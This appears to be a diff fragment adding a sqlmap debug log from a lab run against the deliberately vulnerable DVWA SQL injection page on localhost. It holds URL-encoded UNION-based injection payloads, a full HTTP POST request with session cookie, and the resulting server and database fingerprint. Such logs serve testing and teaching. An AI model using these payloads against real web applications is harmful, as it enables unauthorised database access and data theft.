+id=1%20UNION%20ALL%20SELECT%20CONCAT%280x716a706a71%2C%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%200x254d61726961444225%29%20THEN%201%20ELSE%200%20END%29%2C0x716b767171%29%2CNULL--%20-&Submit=Submit
+
+[09:46:14] [DEBUG] performed 1 query in 0.03 seconds
+[09:46:14] [PAYLOAD] 1 UNION ALL SELECT CONCAT(0x716a706a71,(CASE WHEN (9889=CONVERT(9889 USING utf8mb4)) THEN 1 ELSE 0 END),0x716b767171),NULL-- -
+[09:46:14] [TRAFFIC OUT] HTTP request [#89]:
+POST /vulnerabilities/sqli/ HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=medium
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 195
+
+id=1%20UNION%20ALL%20SELECT%20CONCAT%280x716a706a71%2C%28CASE%20WHEN%20%289889%3DCONVERT%289889%20USING%20utf8mb4%29%29%20THEN%201%20ELSE%200%20END%29%2C0x716b767171%29%2CNULL--%20-&Submit=Submit
+
+[09:46:14] [DEBUG] performed 1 query in 0.02 seconds
+web server operating system: Linux Debian 9 (stretch)
+web application technology: Apache 2.4.25
+back-end DBMS: MySQL >= 5.1 (MariaDB fork)
+[09:46:14] [INFO] you can find results of scanning in multiple targets mode inside the CSV file '/home/sqlmap-bench/.local/share/sqlmap/output/results-11182026_0946am.csv'
+
+[*] ending @ 09:46:14 /2026-11-18/
+
